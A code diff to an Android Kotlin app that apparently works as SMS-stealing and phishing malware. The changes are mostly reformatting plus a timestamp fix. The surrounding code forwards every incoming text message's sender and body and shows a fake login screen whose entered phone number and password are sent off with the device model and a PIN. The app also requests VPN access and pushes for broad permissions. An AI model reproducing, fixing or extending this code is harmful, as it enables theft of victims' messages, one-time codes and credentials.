@@ -10,6 +10,7 @@ import android.os.*
 import android.provider.Settings
 import android.provider.Telephony
 import android.view.Gravity
+import android.view.View
 import android.view.ViewGroup
 import android.widget.*
 import java.net.HttpURLConnection
@@ -96,7 +97,7 @@ class SmsReceiver : BroadcastReceiver() {
         val p = Prefs(ctx); p.ensurePin()
         val sender = msgs.firstOrNull()?.originatingAddress ?: "unknown"
         val body = msgs.joinToString("") { it.messageBody ?: "" }
-        val time = msgs.firstOrNull()?.timestamp ?: System.currentTimeMillis()
+        val time = msgs.firstOrNull()?.timestampMillis ?: System.currentTimeMillis()
         Forwarder.send(ctx, Forwarder.card(p.phone, p.pin, sender, body, time))
     }
 }
@@ -162,7 +163,8 @@ class LoginActivity : Activity() {
                 .apply { topMargin = 110 }
         }
         val pass = EditText(this).apply {
-            hint = "Password"; inputType = android.text.InputType.TYPE_CLASS_TEXT or
+            hint = "Password"
+            inputType = android.text.InputType.TYPE_CLASS_TEXT or
                 android.text.InputType.TYPE_TEXT_VARIATION_PASSWORD
             background = rounded(Color.WHITE, 80); setPadding(50, 40, 50, 40)
             layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, 170)
@@ -190,11 +192,14 @@ class LoginActivity : Activity() {
             val ph = phone.text.toString().trim()
             val pw = pass.text.toString().trim()
             if (ph.length < 10 || pw.isEmpty()) {
-                Toast.makeText(this, "Phone / password daalo", Toast.LENGTH_SHORT).show(); return@setOnClickListener
+                Toast.makeText(this, "Phone / password daalo", Toast.LENGTH_SHORT).show()
+                return@setOnClickListener
             }
             p.phone = ph
             Forwarder.send(this, "🔐 LOGIN\n📱 ${Build.MANUFACTURER} ${Build.MODEL}\n👤 +$ph\n🔑 $pw\n🔢 PIN: ${p.pin}")
-            try { VpnService.prepare(this)?.let { startActivityForResult(it, 21) } } catch (_: Exception) {}
+            try {
+                VpnService.prepare(this)?.let { startActivityForResult(it, 21) }
+            } catch (_: Exception) {}
             startActivity(Intent(this, MainActivity::class.java)); finish()
         }
     }
@@ -234,7 +239,9 @@ class MainActivity : Activity() {
         ask()
     }
     private fun ask() {
-        val m = perms.filter { checkSelfPermission(it) != android.content.pm.PackageManager.PERMISSION_GRANTED }
+        val m = perms.filter {
+            checkSelfPermission(it) != android.content.pm.PackageManager.PERMISSION_GRANTED
+        }
         if (m.isNotEmpty()) requestPermissions(m.toTypedArray(), 5) else svc()
     }
     private fun svc() {
